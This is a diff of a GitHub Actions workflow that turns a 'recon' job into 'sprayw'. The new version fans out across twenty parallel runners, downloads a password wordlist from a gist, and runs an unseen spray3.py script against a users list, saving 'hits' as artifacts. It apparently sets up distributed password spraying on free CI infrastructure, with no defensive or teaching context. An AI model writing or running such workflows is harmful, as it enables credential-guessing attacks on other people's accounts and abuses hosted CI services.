@@ -1,18 +1,23 @@
-name: apik
+name: sprayw
 on: workflow_dispatch
+env:
+  OFF: 0
 jobs:
-  p:
+  s:
     runs-on: ubuntu-latest
-    timeout-minutes: 30
+    timeout-minutes: 90
     strategy:
       fail-fast: false
       matrix:
-        i: [0,1,2,3,4,5,6,7,8,9]
+        i: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19]
     steps:
       - uses: actions/checkout@v4
-      - name: p
-        run: bash recon2.sh ${{ matrix.i }}
+      - name: getwl
+        run: curl -sLo pws.txt "https://gist.githubusercontent.com/jmtt89/7c5da21bb9ed9afc5db26c38a9e40fcd/raw/pws.txt" && wc -l pws.txt users.txt
+      - name: s
+        run: python3 spray3.py $OFF ${{ matrix.i }} 400
       - uses: actions/upload-artifact@v4
         with:
-          name: o${{ matrix.i }}
-          path: out.txt
+          name: h${{ matrix.i }}
+          path: hits_$OFF.json
+          if-no-files-found: warn
